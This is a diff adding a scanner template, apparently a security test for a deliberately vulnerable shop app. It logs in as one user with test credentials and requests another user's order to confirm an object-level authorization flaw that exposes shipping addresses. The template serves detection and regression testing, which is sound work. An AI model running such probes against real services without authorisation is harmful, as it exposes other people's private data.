@@ -1,0 +1,38 @@
+id: vuln-shop-02-idor
+
+info:
+  name: vuln-shop VULN-02 - one buyer can read another buyer's order
+  author: kurtis-h
+  severity: high
+  description: |
+    Signed in as bob, GET /api/orders/1 returns alice's order with her shipping
+    address. The fix answers 404, so order ids can't even be probed.
+  tags: idor,bola,vuln-shop
+
+http:
+  - raw:
+      - |
+        POST /api/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"bob","password":"bob123"}
+      - |
+        GET /api/orders/1 HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer {{token}}
+
+    extractors:
+      - type: json
+        name: token
+        internal: true
+        part: body
+        json:
+          - ".token"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code_2 == 200"
+          - 'contains(body_2, "123 Alice Lane")'
+        condition: and
